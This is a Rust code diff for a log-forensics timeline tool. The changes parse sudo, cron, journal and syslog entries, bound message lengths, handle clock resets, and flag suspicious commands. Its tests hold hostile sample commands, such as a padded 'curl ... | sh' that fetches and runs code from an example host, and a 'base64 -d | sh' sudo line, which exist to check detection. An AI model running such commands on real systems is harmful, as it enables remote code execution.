@@ -122,9 +122,15 @@ pub struct Event {
 }
 
 impl Event {
-    /// An ordinary event.
+    /// An ordinary event. Of a very long text the start is kept, and how much more there is: anybody can write a
+    /// message of megabytes into the journal, and all events are kept in memory.
     pub fn new(at: i64, source: Source, who: impl AsRef<str>, what: impl AsRef<str>, from: &str) -> Event {
-        Event { at, source, level: Level::Info, who: sanitize(who.as_ref()), what: sanitize(what.as_ref()), from: from.to_string(), why: String::new(), times: 1, until: 0 }
+        let what = what.as_ref();
+        let what = match what.char_indices().nth(TEXT) {
+            Some((end, _)) => sanitize(&format!("{}… (cut here, {} more characters)", &what[..end], what[end..].chars().count())),
+            None => sanitize(what),
+        };
+        Event { at, source, level: Level::Info, who: sanitize(&ellipsize(who.as_ref(), NAME)), what, from: from.to_string(), why: String::new(), times: 1, until: 0 }
     }
 
     /// One that deserves a look, and why.
@@ -153,6 +159,9 @@ pub struct Timeline {
 
 /// At most this many events are kept.
 const MAX_EVENTS: usize = 20_000;
+/// So many characters of what happened are kept, and of an account's name (LOGIN_NAME_MAX).
+const TEXT: usize = 4000;
+const NAME: usize = 256;
 /// At most this many files are looked at, fewer where their paths are longer than [`PATH`].
 const MAX_FILES: usize = 400_000;
 /// A path counts once more for each so many bytes of it: anybody can make files whose paths have thousands,
@@ -247,7 +256,8 @@ pub fn moment(s: &str, now: i64) -> Option<i64> {
     Some(if z.starts_with('-') { utc + off } else { utc - off })
 }
 
-/// "Dec 24 10:00:05", the traditional syslog stamp, which has no year: the last such day before `now`.
+/// "Dec 24 10:00:05", the traditional syslog stamp, which has no year: the last such day before `now`, by this
+/// machine's own calendar, whose year can be another than UTC's.
 fn syslog_moment(s: &str, now: i64) -> Option<i64> {
     const M: [&str; 12] = ["Jan", "Feb", "Mar", "Apr", "May", "Jun", "Jul", "Aug", "Sep", "Oct", "Nov", "Dec"];
     let mut w = s.split_whitespace();
@@ -256,7 +266,7 @@ fn syslog_moment(s: &str, now: i64) -> Option<i64> {
     let d: i32 = w.next()?.parse().ok()?;
     let t = numbers(w.next()?);
     let [h, mi, se] = t[..] else { return None };
-    let year = crate::util::civil(now.max(0) as u64).0 as i32;
+    let year: i32 = stamp(now).get(..4)?.parse().ok()?;
     [year, year - 1].into_iter().filter_map(|y| local(y, mo, d, h, mi, se)).find(|t| *t <= now + 86_400)
 }
 
@@ -353,11 +363,12 @@ pub fn btmp_events(bytes: &[u8], file: &str, from: i64, to: i64, known: &[String
 
 // ------------------------------------------------------------------------------- the journal
 
-/// `e` with what the command `c` in it shows, the plainest sign of several.
+/// `e` with what the command `c` in it shows, the plainest sign of several, or that it is too long to be judged whole.
 fn judged(e: Event, c: &str) -> Event {
-    match crate::security::script::judge(c, false).iter().max_by_key(|s| s.sure) {
-        Some(s) => e.flag(if s.sure { Level::Alert } else { Level::Review }, s.what),
-        None => e,
+    match (crate::security::script::judge(c, false).iter().max_by_key(|s| s.sure), crate::sys::suspect::out_of_sight(c)) {
+        (Some(s), _) => e.flag(if s.sure { Level::Alert } else { Level::Review }, s.what),
+        (None, Some(long)) => e.flag(Level::Review, &format!("the command {long}")),
+        (None, None) => e,
     }
 }
 
@@ -381,33 +392,44 @@ const REFUSALS: &[&str] = &[
 /// as `NAME=value` with " ; " between them (new_logline in sudo's lib/eventlog/eventlog.c; sudo-rs has TTY,
 /// PWD, USER and COMMAND). Only control characters are escaped in a value, and the directory, the
 /// variables and the command are whatever the person chose: where a field stands there twice, one of them
-/// is made up, and the line is shown whole.
+/// is made up, and the line is shown whole. A line too long for syslog goes on in the next messages, which
+/// sudo begins with the name and "(command continued)", and sudo-rs with "[...]" and nothing else.
 fn sudo_event(at: i64, msg: &str, from: &str) -> Option<Event> {
     const FIELDS: [&str; 9] = ["HOST=", "TTY=", "CHROOT=", "PWD=", "USER=", "GROUP=", "TSID=", "ENV=", "COMMAND="];
     const TWICE: &str = "a directory, a variable or an argument imitates sudo's own fields, so who ran what can be read in two ways: look at the whole line (T1036)";
     let clean = crate::report::process::line_without_secrets;
     let ev = |who: &str, what: String| Event::new(at, Source::Privilege, who, what, from);
+    let rest = |who: &str, more: &str| {
+        let e = judged(ev(who, format!("sudo, the rest of that command: {}", clean(more))), more);
+        let fields = more.contains("COMMAND=") || more.contains(" ; USER=");
+        if e.level != Level::Alert && fields { e.flag(Level::Review, "sudo's own fields in the rest of a long line: the directory before them is that long, or an argument imitates them, so look at the whole line (T1036)") } else { e }
+    };
+    if let Some(more) = msg.strip_prefix("[...] ") {
+        return Some(rest("", more.strip_suffix(" [...]").unwrap_or(more).trim()));
+    }
     let (who, line) = msg.split_once(" : ")?;
     let line = line.trim_start();
-    // a long line goes on in the next message
     if let Some(more) = line.strip_prefix("(command continued) ") {
-        let e = judged(ev(who, format!("sudo, the rest of that command: {}", clean(more))), more);
-        return Some(if e.level != Level::Alert && (more.contains("COMMAND=") || more.contains(" ; USER=")) { e.flag(Level::Review, TWICE) } else { e });
+        return Some(rest(who, more));
     }
-    let start = std::iter::once(0).chain(line.match_indices(" ; ").map(|(i, _)| i + 3)).find(|i| FIELDS.iter().any(|f| line[*i..].starts_with(f)))?;
-    let (reason, fields) = (line[..start].trim_end_matches(" ; "), &line[start..]);
+    let start = std::iter::once(0).chain(line.match_indices(" ; ").map(|(i, _)| i + 3)).find(|i| FIELDS.iter().any(|f| line[*i..].starts_with(f)));
+    let (reason, fields) = line.split_at(start.unwrap_or(line.len()));
+    let reason = reason.trim_end().trim_end_matches(" ;");
     // what a field holds, and whether it is there more than once
     let field = |name: &str| {
         let mut v = std::iter::once(0).chain(fields.match_indices(" ; ").map(|(i, _)| i + 3)).filter(|i| fields[*i..].starts_with(name)).map(|i| &fields[i + name.len()..]);
         (v.next(), v.next().is_some())
     };
     let ((command, c2), (user, u2)) = (field("COMMAND="), field("USER="));
-    let command = command?;
-    let what = if c2 || u2 { fields.to_string() } else { command.to_string() };
-    let what = clean(&what);
-    if REFUSALS.iter().any(|r| reason.contains(r)) {
-        let why = if c2 || u2 { TWICE } else if reason.contains("password") { "no password, or a wrong one: the command didn't run (T1548.003)" } else { "refused: the account may not do that, and the command didn't run (T1548.003)" };
-        return Some(ev(who, format!("sudo refused ({reason}): {what}")).flag(Level::Review, why));
+    let refusal = REFUSALS.iter().any(|r| reason.contains(r));
+    let why = if reason.contains("password") { "no password, or a wrong one: the command didn't run (T1548.003)" } else { "refused: the account may not do that, and the command didn't run (T1548.003)" };
+    let Some(command) = command else {
+        // the directory in front of the command filled the message
+        return refusal.then(|| ev(who, format!("sudo refused ({reason}): the command is under \"the rest of that command\", at the same time")).flag(Level::Review, why));
+    };
+    let what = clean(if c2 || u2 { fields } else { command });
+    if refusal {
+        return Some(ev(who, format!("sudo refused ({reason}): {what}")).flag(Level::Review, if c2 || u2 { TWICE } else { why }));
     }
     if !reason.is_empty() {
         return Some(ev(who, format!("sudo complained ({reason}) about: {what}")));
@@ -642,9 +664,10 @@ struct Told {
 }
 
 /// How journalctl is asked for one of [`ASKED`]: the newest messages first (-r), because -n together with
-/// --since keeps the oldest entries up to systemd 254 and the newest since 255.
+/// --since keeps the oldest entries up to systemd 254 and the newest since 255; and with --all, without which
+/// a message of more than 4096 bytes comes as null, so that padding would hide a command.
 fn question(source: Source, programs: &[&str], from: i64, to: i64) -> Vec<String> {
-    let mut argv: Vec<String> = ["journalctl", "-q", "--no-pager", "-o", "json", "-r", "-n"].map(String::from).into();
+    let mut argv: Vec<String> = ["journalctl", "-q", "--no-pager", "--all", "-o", "json", "-r", "-n"].map(String::from).into();
     argv.extend([MAX_MESSAGES.to_string(), format!("--since=@{from}"), format!("--until=@{to}"), "--output-fields=MESSAGE,MESSAGE_ID,SYSLOG_IDENTIFIER,_COMM,UNIT,USER_UNIT,COREDUMP_EXE".into()]);
     match source {
         Source::Service => argv.extend(UNITS.iter().map(|(i, ..)| format!("MESSAGE_ID={i}"))),
@@ -690,11 +713,39 @@ fn journal_time(line: &str) -> Option<i64> {
     Some(v.get("__REALTIME_TIMESTAMP")?.as_str()?.parse::<i64>().ok()? / 1_000_000)
 }
 
-/// Whether the journal has anything from before `from`, so that what it says of the time after is all there was.
-/// Only the system's own journal counts (--system): an account's can go back for years where the system's was
-/// cut to its size limit.
-fn journal_reaches(ctx: &Ctx, from: i64) -> bool {
-    ctx.have("journalctl") && !ctx.cmd(&["journalctl", "-q", "--system", "--no-pager", "-o", "json", "-r", "-n", "1", &format!("--until=@{from}"), "--output-fields=MESSAGE_ID"]).out.trim().is_empty()
+/// Whether the journal has anything from before `from`, so that what it says of the time after is all there was;
+/// None where the clock was set since that was written, whose date proves nothing then: a machine without a
+/// clock of its own writes its first messages with an old one. Only the system's own journal counts
+/// (--system): an account's can go back for years where the system's was cut to its size limit.
+fn journal_reaches(ctx: &Ctx, from: i64) -> Option<bool> {
+    if !ctx.have("journalctl") {
+        return Some(false);
+    }
+    let o = ctx.cmd(&["journalctl", "-q", "--system", "--no-pager", "-o", "json", "-r", "-n", "1", &format!("--until=@{from}"), "--output-fields=MESSAGE_ID"]);
+    let Some(line) = o.out.lines().next() else { return Some(false) };
+    let boot = ctx.root.read_string("/proc/sys/kernel/random/boot_id").unwrap_or_default().trim().replace('-', "");
+    let set = started_by(line, &boot).is_some_and(|t| t.abs_diff(started()) > 300);
+    (!set).then_some(true)
+}
+
+/// When the machine started, by the clock with which a line of `journalctl -o json` was written; None for one of
+/// another start than `boot`, whose clock nothing here can tell.
+fn started_by(line: &str, boot: &str) -> Option<i64> {
+    let v: serde_json::Value = serde_json::from_str(line).ok()?;
+    let seconds = |k: &str| Some(v.get(k)?.as_str()?.parse::<i64>().ok()? / 1_000_000);
+    (v.get("_BOOT_ID")?.as_str()? == boot).then_some(())?;
+    seconds("__REALTIME_TIMESTAMP")?.checked_sub(seconds("__MONOTONIC_TIMESTAMP")?)
+}
+
+/// The same by the clock as it is now. The time a machine sleeps isn't counted (CLOCK_MONOTONIC, as in the journal).
+fn started() -> i64 {
+    let clock = |id| {
+        // SAFETY: clock_gettime writes into the timespec it is given.
+        let mut t: libc::timespec = unsafe { std::mem::zeroed() };
+        unsafe { libc::clock_gettime(id, &mut t) };
+        t.tv_sec as i64
+    };
+    clock(libc::CLOCK_REALTIME) - clock(libc::CLOCK_MONOTONIC)
 }
 
 /// The stamp a line of syslog's begins with, and the rest of it: the ISO stamps rsyslog writes by default
@@ -708,6 +759,15 @@ fn syslog_line(l: &str, now: i64) -> Option<(i64, &str)> {
     }
 }
 
+/// A message of the kernel without the kernel's own stamp, "[ 3325.226681] ", which rsyslog leaves in front of it on
+/// Debian 12 and which the journal doesn't have.
+fn without_uptime(msg: &str) -> &str {
+    match msg.trim_start().strip_prefix('[').and_then(|r| r.split_once("] ")) {
+        Some((t, m)) if t.trim_start().bytes().all(|c| c.is_ascii_digit() || c == b'.') => m,
+        _ => msg,
+    }
+}
+
 /// /var/log/auth.log, secure and the like as events. rsyslog can write a line that comes again as "message
 /// repeated 5 times: [ … ]".
 pub fn syslog_events(text: &str, file: &str, now: i64) -> Vec<Event> {
@@ -717,9 +777,11 @@ pub fn syslog_events(text: &str, file: &str, now: i64) -> Vec<Event> {
             // host program[pid]: message
             let (_, rest) = rest.split_once(' ')?;
             let (tag, msg) = rest.split_once(": ")?;
+            let program = tag.split('[').next().unwrap_or(tag);
             let again = msg.trim().strip_prefix("message repeated ").and_then(|r| r.split_once(" times: [ ")).and_then(|(n, m)| Some((n.parse::<usize>().ok()?, m.strip_suffix(']')?)));
             let (times, msg) = again.unwrap_or((1, msg));
-            let e = message(at, tag.split('[').next().unwrap_or(tag), msg, file)?;
+            let msg = if program == "kernel" { without_uptime(msg) } else { msg };
+            let e = message(at, program, msg, file)?;
             Some(if times > 1 { Event { times, until: at, ..e } } else { e })
         })
         .collect()
@@ -1177,6 +1239,10 @@ fn merge(events: Vec<Event>) -> Vec<Event> {
             Entry::Occupied(i) => {
                 let first = &mut out[*i.get()];
                 first.times += e.times;
+                // two long commands can differ where both were cut: what is said is the worst of them
+                if e.level < first.level {
+                    (first.level, first.why) = (e.level, e.why);
+                }
                 first.until = first.until.max(e.until).max(e.at).max(first.at);
                 first.at = first.at.min(e.at);
             }
@@ -1257,7 +1323,7 @@ impl Gathered {
             if kind.1 {
                 self.line.cut = true;
                 let what = if source == Source::File { format!("files in {}", sanitize(&place)) } else { format!("{}{}", if place.is_empty() { "" } else { "refused: " }, source.label()) };
-                self.note(&what, format!("only the newest {} events are shown, from {} on: choose a shorter window for the others", kind.0.len(), stamp(kind.0.first().map_or(0, |e| e.at))));
+                self.note(&what, format!("only the newest {} events are shown, from {} on: choose a shorter window for the others", kind.0.len(), stamp(kind.0.iter().map(last).min().unwrap_or(0))));
             }
             all.append(&mut kind.0);
         }
@@ -1268,20 +1334,29 @@ impl Gathered {
     }
 }
 
-/// The events of one kind folded and in order, and the oldest left out where there are more than `most`.
+/// When an event happened last: what ran every ten minutes until now is no old event.
+fn last(e: &Event) -> i64 {
+    e.until.max(e.at)
+}
+
+/// The events of one kind folded, and where there are more than `most`, those left out that ended first.
 fn newest((events, cut): &mut (Vec<Event>, bool), most: usize) {
     events.sort_by_key(|e| e.at);
     *events = merge(std::mem::take(events));
     let over = events.len().saturating_sub(most);
-    events.drain(..over);
-    *cut |= over > 0;
+    if over > 0 {
+        events.sort_by_key(last);
+        events.drain(..over);
+        *cut = true;
+    }
 }
 
 /// What the journal and syslog's files say. Both say the same, so the files count only for the time before the
 /// journal's own messages begin: on the Red Hat family it is in memory, and each restart empties it.
 fn told(g: &mut Gathered, ctx: &Ctx, now: i64) {
     let (from, to) = (g.line.from, g.line.to);
-    let reaches = journal_reaches(ctx, from);
+    let reach = journal_reaches(ctx, from);
+    let reaches = reach == Some(true);
     let mut kinds = match journal(ctx, from, to) {
         Ok(v) => v,
         Err(e) => {
@@ -1326,13 +1401,18 @@ fn told(g: &mut Gathered, ctx: &Ctx, now: i64) {
             v
         });
     }
-    let short: Vec<&(Source, &str, &[&str])> = ASKED.iter().filter(|(s, ..)| !reaches && begins.get(s).is_none_or(|b| *b > from)).collect();
-    if !short.is_empty() {
-        let first = short.iter().filter_map(|(s, ..)| begins.get(s).copied()).chain(oldest).min();
-        let of = if short.len() < ASKED.len() { format!("logs of {}", short.iter().map(|(_, label, _)| *label).collect::<Vec<_>>().join(", ")) } else { "logs".into() };
+    // the kinds that don't go back to the start of the window, by when they begin: each has files of its own, or none.
+    // The largest gap is said first
+    let mut short: BTreeMap<Option<i64>, Vec<&str>> = BTreeMap::new();
+    for (s, label, _) in ASKED.iter().filter(|(s, ..)| !reaches && begins.get(s).is_none_or(|b| *b > from)) {
+        short.entry(begins.get(s).copied().into_iter().chain(oldest).min()).or_default().push(label);
+    }
+    let set = if reach.is_none() { ". The journal has older entries, but the clock was set since, or the machine slept, so their dates prove nothing" } else { "" };
+    for (first, labels) in short.into_iter().rev() {
+        let of = if labels.len() < ASKED.len() { format!("logs of {}", labels.join(", ")) } else { "logs".into() };
         g.note(&of, match first {
-            Some(t) => format!("neither the journal nor a log file goes back further than {}", stamp(t)),
-            None => "neither the journal nor a log file has anything from this time".into(),
+            Some(t) => format!("neither the journal nor a log file goes back further than {}{set}", stamp(t)),
+            None => format!("neither the journal nor a log file has anything from this time{set}"),
         });
     }
 }
@@ -1404,13 +1484,19 @@ pub fn wtmpdb_events(text: &str, now: i64) -> Vec<Event> {
     text.lines()
         .filter_map(|l| {
             let w: Vec<&str> = l.split_whitespace().collect();
+            // the last line, "wtmpdb begins 2026-12-24T10:00:00+0100", says since when there are records
+            if w.starts_with(&["wtmpdb", "begins"]) {
+                return None;
+            }
             let i = w.iter().position(|x| x.len() >= 19 && x.as_bytes()[4] == b'-' && x.contains('T'))?;
             let at = moment(w[i], now)?;
             if w[0] == "reboot" || w[0] == "soft-reboot" {
                 return Some(Event::new(at, Source::Machine, "", format!("the machine started (kernel {})", w.get(i - 1).unwrap_or(&"")), "wtmpdb"));
             }
             let host = if i > 2 { format!("from {}", w[2]) } else { "here".into() };
-            let e = Event::new(at, Source::Login, w[0], format!("logged in {host} on {}", w.get(1).unwrap_or(&"?")), "wtmpdb");
+            // (su from a job has no terminal)
+            let on = if i > 1 { format!(" on {}", w[1]) } else { String::new() };
+            let e = Event::new(at, Source::Login, w[0], format!("logged in {host}{on}"), "wtmpdb");
             Some(if w[0] == "root" && i > 2 { e.flag(Level::Review, "root logged in over the network: usually nobody should have to (T1078.003)") } else { e })
         })
         .collect()
@@ -1467,6 +1553,25 @@ mod tests {
         let t = syslog_moment("Dec 25 10:00:00", NOW).unwrap();
         assert_eq!(stamp(t).get(..4), Some("2025"));
         assert!(syslog_moment("Dec  3 10:00:00", NOW).is_some() && syslog_moment("Foo 3 10:00:00", NOW).is_none());
+    }
+
+    /// East of UTC the new year begins while UTC still has the old one.
+    #[test]
+    fn a_stamp_without_a_year_takes_it_from_the_local_calendar() {
+        // the zone is the whole process's, so another one looks at it
+        const CHILD: &str = "CTRLPANEL_TEST_ZONE";
+        if std::env::var_os(CHILD).is_none() {
+            let me = "sys::forensics::timeline::tests::a_stamp_without_a_year_takes_it_from_the_local_calendar";
+            let o = std::process::Command::new(std::env::current_exe().unwrap()).args(["--exact", me]).env("TZ", "JST-9").env(CHILD, "1").output().unwrap();
+            let said = String::from_utf8_lossy(&o.stdout);
+            assert!(o.status.success() && said.contains("1 passed"), "{said}{}", String::from_utf8_lossy(&o.stderr));
+            return;
+        }
+        // 2027-01-01 08:30 in Tokyo, 23:30 of the last day of 2026 in UTC
+        let now = 1_798_759_800;
+        assert_eq!(syslog_moment("Jan  1 08:10:05", now), Some(now - 1195));
+        // and a line of last New Year read on the last day of the year isn't tomorrow's
+        assert_eq!(syslog_moment("Jan  1 11:00:00", now - 16 * 3600).map(stamp).as_deref(), Some("2026-01-01 11:00:00"));
     }
 
     /// A time line of `ctx` around [`NOW`], and what was said of each source.
@@ -1562,6 +1667,13 @@ mod tests {
         assert_eq!(m("kernel", "device eth0 entered promiscuous mode").unwrap().source, Source::Kernel);
         assert!(m("kernel", "veth1624436: entered promiscuous mode").is_none_or(|e| e.level == Level::Info));
         assert!(m("kernel", "usb 1-1: SerialNumber: 1").is_none() && m("nginx", "x").is_none() && m("sshd", "Connection closed").is_none());
+        // padding hides no command, however long the message is, and what is kept of it is bounded, which it says
+        let x = "x".repeat(5000);
+        let e = m("CROND", &format!("(root) CMD (: {x}; curl -s http://203.0.113.9/a | sh)")).unwrap();
+        assert!(e.why.contains("downloads something and runs it") && e.what.ends_with("x… (cut here, 1042 more characters)") && e.what.chars().count() < TEXT + 50, "{} {}", e.why, &e.what[e.what.len() - 60..]);
+        let e = m("CROND", &format!("(root) CMD (: {}; curl -s http://203.0.113.9/a | sh)", x.repeat(30))).unwrap();
+        assert!(e.level == Level::Review && e.why.contains("the command is 146 KB long, and only the start of it was judged"), "{}", e.why);
+        assert_eq!(m("sudo", &format!("{x} : PWD=/ ; USER=root ; COMMAND=/bin/ls")).unwrap().who.chars().count(), NAME);
         // text a stranger chose: control characters never reach the screen
         assert!(!m("sshd", "Failed password for invalid user a\u{1b}[31m from x port 1").unwrap().who.contains('\u{1b}'));
         for t in ["", " ", "(", "Accepted ", "Failed ", "(to ", "COMMAND=", "new user: ", " CMD ("] {
@@ -1593,6 +1705,18 @@ mod tests {
         // a line longer than syslog takes goes on in the next message
         assert!(m("eve : (command continued) | base64 -d | sh ; USER=root ; COMMAND=/bin/sh").level != Level::Info);
         assert_eq!(m("eve : (command continued) and more words").what, "sudo, the rest of that command: and more words");
+        // as sudo-rs 0.2.13 writes it (Ubuntu 26.04): without the name, and marked at both seams
+        assert_eq!(m("alice :  PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/sh -c true; echo [...]").what, "sudo as root: /usr/bin/sh -c true; echo [...]");
+        assert_eq!(m("[...]  and more : words [...]").what, "sudo, the rest of that command: and more : words");
+        let e = m("[...] xxxx; curl http://203.0.113.9/a | sh");
+        assert!(e.level == Level::Alert && e.who.is_empty() && e.why.contains("downloads something and runs it"), "{e:?}");
+        assert_eq!(m("[...] /srv ; USER=root ; COMMAND=/bin/sh").level, Level::Review);
+        // where the directory fills the first message, the refusal is in that one and the command in the next
+        for t in ["alice : a password is required ;", "alice : a password is required ; TTY=pts/0 ;"] {
+            let e = m(t);
+            assert!(e.what == "sudo refused (a password is required): the command is under \"the rest of that command\", at the same time" && e.level == Level::Review && e.why.contains("didn't run"), "{e:?}");
+        }
+        assert!(message(1, "sudo", "alice : unable to resolve host web01 ; TTY=pts/0 ;", "j").is_none());
         assert!(message(1, "sudo", "pam_unix(sudo:session): session opened for user root(uid=0) by alice(uid=1000)", "j").is_none());
         assert_eq!(m("pam_unix(sudo:auth): authentication failure; logname=alice uid=1000 euid=0 tty=/dev/pts/0 ruser=alice rhost=  user=alice").who, "alice");
     }
@@ -1661,13 +1785,15 @@ mod tests {
         let sudo = told_by(Source::Privilege, from, &[(NOW - 3600, "sudo", "      al : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/ls"), (NOW - 60, "sudo", "      al : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/id")]);
         let cron = told_by(Source::Job, from, &[(NOW - 1800, "CROND", "(root) CMD (/usr/local/bin/x)")]);
         let empty: Vec<(String, String)> = [Source::Login, Source::Account, Source::Service, Source::Kernel].map(|s| told_by(s, from, &[])).into();
-        let mut cmds: Vec<(&str, i32, &str)> = empty.iter().chain([&sudo, &cron]).map(|(a, o)| (a.as_str(), 0, o.as_str())).collect();
+        let cmds: Vec<(&str, i32, &str)> = empty.iter().chain([&sudo, &cron]).map(|(a, o)| (a.as_str(), 0, o.as_str())).collect();
         let (t, said) = line_of(&root, Family::Rhel, &cmds, from);
         let has = |w: &str| t.events.iter().filter(|e| format!("{} {}", e.who, e.what).contains(w)).count();
         assert_eq!((has("eve account made"), has("eve SSH login"), has("/bin/ls"), has("/bin/id")), (1, 1, 1, 1), "{:#?}\n{said}", t.events);
         let job = t.events.iter().find(|e| e.source == Source::Job).unwrap();
         assert_eq!((job.at, job.times), (day(3), 2), "the file's and the journal's, folded: {job:?}");
-        assert!(said.contains("logs: Err") && said.contains(&stamp(day(4))), "nothing goes back to the start of the window, and that is said: {said}");
+        for (of, t) in [("sshd, sudo and su, the account tools", day(4)), ("scheduled jobs", day(3)), ("units, the kernel", NOW - 3600)] {
+            assert!(said.contains(&format!("logs of {of}: Err(\"neither the journal nor a log file goes back further than {}\")", stamp(t))), "nothing goes back to the start of the window, and that is said of each kind: {said}");
+        }
         // a window the files cover: only units and the kernel, which no file here has, are said to begin later
         let near = day(1);
         let cron = told_by(Source::Job, near, &[(NOW - 1800, "CROND", "(root) CMD (/usr/local/bin/x)")]);
@@ -1675,9 +1801,16 @@ mod tests {
         assert!(said.contains(&format!("logs of units, the kernel: Err(\"neither the journal nor a log file goes back further than {}", stamp(NOW - 1800))), "{said}");
         // with a journal that reaches back the files aren't asked again
         let reach = format!("journalctl -q --system --no-pager -o json -r -n 1 --until=@{from} --output-fields=MESSAGE_ID");
-        cmds.push((&reach, 0, "{\"__REALTIME_TIMESTAMP\":\"1\"}\n"));
-        let (t, said) = line_of(&root, Family::Rhel, &cmds, from);
-        assert!(!t.events.iter().any(|e| e.who == "eve") && !said.contains("secure") && !said.contains("logs"), "{said}");
+        put(&root, "/proc/sys/kernel/random/boot_id", b"01234567-89ab-cdef-0123-456789abcdef\n");
+        let older = |boot: &str, started: i64| format!("{{\"_BOOT_ID\":\"{boot}\",\"__REALTIME_TIMESTAMP\":\"{}000000\",\"__MONOTONIC_TIMESTAMP\":\"7000000\"}}\n", started + 7);
+        let this = "0123456789abcdef0123456789abcdef";
+        for entry in [older(this, started()), older("another", 1)] {
+            let (t, said) = line_of(&root, Family::Rhel, &[&cmds[..], &[(&reach, 0, &entry)]].concat(), from);
+            assert!(!t.events.iter().any(|e| e.who == "eve") && !said.contains("secure") && !said.contains("logs"), "{said}");
+        }
+        // but not by an entry from before the clock was set: a machine without a clock starts in the past
+        let (t, said) = line_of(&root, Family::Rhel, &[&cmds[..], &[(&reach, 0, &older(this, started() - 86_400 * 200))]].concat(), from);
+        assert!(t.events.iter().any(|e| e.who == "eve") && said.contains(&format!("logs of units, the kernel: Err(\"neither the journal nor a log file goes back further than {}. The journal has older entries, but the clock was set since", stamp(NOW - 3600))), "{said}");
         // without one they are all there is
         let (t, said) = line_of(&root, Family::Rhel, &[], from);
         assert!(t.events.iter().filter(|e| e.what.contains("/bin/ls")).count() == 1 && said.contains("journalctl isn't here"), "{said}");
@@ -1690,6 +1823,7 @@ mod tests {
     fn a_full_journal_says_from_when_on_it_was_read() {
         let q = question(Source::Job, ASKED[3].2, 1, 2);
         assert!(q.contains(&"SYSLOG_IDENTIFIER=CROND".to_string()) && q.contains(&"-r".to_string()), "cronie's jobs, and the newest first: {q:?}");
+        assert!(q.contains(&"--all".to_string()), "without it a long message comes as null: {q:?}");
         let root = scratch("full");
         let from = NOW - 86_400;
         let many: Vec<(i64, &str, &str)> = (0..MAX_MESSAGES as i64).map(|i| (NOW - MAX_MESSAGES as i64 + i, "sshd", "Connection closed by 203.0.113.9 port 5")).collect();
@@ -1761,6 +1895,14 @@ mod tests {
         let said: Vec<&str> = t.read.iter().filter(|r| r.1.is_err()).map(|r| r.0.as_str()).collect();
         assert_eq!(said, ["refused: login", "files in /tmp"], "{:?}", t.read);
         assert!(t.events.is_sorted_by_key(|e| e.at) && t.events.last().unwrap().at >= 3 * MAX_EVENTS as i64 - 1, "the newest are kept");
+        // what began before all the others and still runs is one of the newest, and what is said of the time holds for it
+        let mut g = Gathered { line: Timeline { from: 0, to: NOW, ..Default::default() }, ..Default::default() };
+        let job = |at, c: &str| Event::new(at, Source::Job, "root", format!("ran: {c}"), "cron");
+        g.take("cron", (0..MAX_EVENTS as i64 + 50).flat_map(|i| [job(i * 60, "beacon"), job(i * 60 + 30, &i.to_string())]).collect());
+        let t = g.done();
+        let (b, first) = (&t.events[0], &t.events[1]);
+        assert!(t.events.len() == MAX_EVENTS && b.at == 0 && b.what.starts_with(&format!("ran: beacon ({} times, last ", MAX_EVENTS + 50)), "{b:?}");
+        assert!(t.read.iter().any(|(n, r)| n == "job" && r.as_ref().is_err_and(|r| r.contains(&format!("events are shown, from {} on", stamp(first.at))))), "{:?}", t.read);
     }
 
     /// A place with very many files runs out by itself: the others are read to their end, and it is named.
@@ -1817,8 +1959,12 @@ mod tests {
         let e = syslog_events("Dec 22 10:00:00 web01 sshd[9]: message repeated 5 times: [ Failed password for root from 203.0.113.9 port 5 ssh2]\n", "auth.log", NOW);
         assert_eq!((e.len(), e[0].times, e[0].who.as_str()), (1, 5, "root"));
         assert!(fold(e)[0].what.ends_with("from 203.0.113.9 (5 times, last 2026-12-22 10:00:00)"));
-        let e = wtmpdb_events("alice    pts/0        10.0.0.5         2026-12-23T04:26:40+00:00 - still logged in\nreboot   system boot  6.12.0  2026-12-23T04:00:00+00:00 - still running\n\nwtmpdb begins x\n", NOW);
-        assert_eq!((e.len(), e[0].what.as_str(), e[1].what.as_str()), (2, "logged in from 10.0.0.5 on pts/0", "the machine started (kernel 6.12.0)"));
+        // the kernel's stamp, which rsyslog keeps in kern.log on Debian 12: a container's cable stays one, and one message
+        // is one event
+        let e = syslog_events("Dec 22 10:00:00 web01 kernel: [ 3325.226681] device veth1a2b entered promiscuous mode\nDec 22 10:00:01 web01 kernel: [ 3326.000001] device eth0 entered promiscuous mode\nDec 22 10:00:02 web01 kernel: [13327.500001] device eth0 entered promiscuous mode\n", "kern.log", NOW);
+        assert_eq!((e.len(), e[0].what.as_str(), fold(e.clone()).len()), (2, "device eth0 entered promiscuous mode", 1));
+        let e = wtmpdb_events("alice    pts/0        10.0.0.5         2026-12-23T04:26:40+00:00 - still logged in\nreboot   system boot  6.12.0  2026-12-23T04:00:00+00:00 - still running\nbob                                       2026-12-23T04:26:40+00:00 - 2026-12-23T04:26:41+00:00 (00:00)\n\nwtmpdb begins 2026-12-23T04:00:00+0000\n", NOW);
+        assert_eq!(e.iter().map(|e| (e.who.as_str(), e.what.as_str())).collect::<Vec<_>>(), [("alice", "logged in from 10.0.0.5 on pts/0"), ("", "the machine started (kernel 6.12.0)"), ("bob", "logged in here")]);
     }
 
     #[test]
@@ -1830,6 +1976,12 @@ mod tests {
         // dnf 5 (Fedora 41 and later) and dnf 4: what went for the new package isn't an event of its own
         let five = "2026-12-06T10:00:00+0000 [77] INFO RPM callback transaction start, total 2\n2026-12-06T10:00:01+0000 [77] INFO RPM callback install start \"nmap-4:7.92-9.fc44.x86_64\" total 9\n2026-12-06T10:00:01+0000 [77] INFO RPM callback install start \"bash-0:5.3.0-2.fc44.x86_64\" total 9\n2026-12-06T10:02:01+0000 [77] INFO RPM callback uninstall start \"bash-0:5.3.0-1.fc44.x86_64\" total 9\n";
         assert_eq!(package_events(Family::Rhel, five, "l", NOW).iter().map(|e| e.what.as_str()).collect::<Vec<_>>(), ["installed nmap 4:7.92-9.fc44", "upgraded bash 5.3.0-2.fc44"]);
+        // one update of a package that is there for two architectures, and one of them taken off with an update of the other
+        let rpm = |v: &str, what: &str| format!("2026-12-06T10:00:0{}+0000 [77] INFO RPM callback {what}\n", v);
+        let both = [rpm("0", "transaction start, total 4"), rpm("1", "install start \"glibc-0:2.43-2.fc44.x86_64\" total 9"), rpm("1", "install start \"glibc-0:2.43-2.fc44.i686\" total 9"), rpm("2", "uninstall start \"glibc-0:2.43-1.fc44.i686\" total 9"), rpm("2", "uninstall start \"glibc-0:2.43-1.fc44.x86_64\" total 9")];
